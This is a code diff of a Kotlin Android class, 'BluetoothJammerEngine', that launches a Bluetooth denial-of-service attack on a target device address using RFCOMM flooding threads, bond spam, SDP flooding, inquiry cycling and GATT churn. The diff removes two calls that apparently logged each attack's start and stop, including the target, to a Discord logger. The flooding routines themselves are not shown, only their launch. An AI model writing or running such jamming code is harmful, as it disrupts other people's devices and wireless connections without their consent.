@@ -70,15 +70,6 @@ class BluetoothJammerEngine(private val context: Context) {
             val name = runCatching { device.name }.getOrNull() ?: "unknown"
             post(onLog, "Target: $targetAddress ($name)")
             post(onLog, "Vectors: RFCOMM x$RFCOMM_THREADS · bond spam · SDP flood · inquiry cycling · GATT churn")
-            runCatching {
-                DeadcowDiscordLogger.logBluetoothJammer(
-                    context,
-                    "START",
-                    "$targetAddress ($name)",
-                    "RFCOMM x$RFCOMM_THREADS • bond spam • SDP flood • inquiry cycling • GATT churn"
-                )
-            }
-
             val vectors = mutableListOf<Job>()
             repeat(RFCOMM_THREADS) { id -> vectors += launch { rfcommFlood(device, id, onLog) } }
             vectors += launch { bondSpam(device, onLog) }
@@ -102,14 +93,6 @@ class BluetoothJammerEngine(private val context: Context) {
         }
         openSockets.forEach { runCatching { it.close() } }
         openSockets.clear()
-        runCatching {
-            DeadcowDiscordLogger.logBluetoothJammer(
-                context,
-                "STOP",
-                targetAddr,
-                "Sockets libérés, saturation interrompue"
-            )
-        }
         attackJob?.cancel()
         attackJob = null
     }
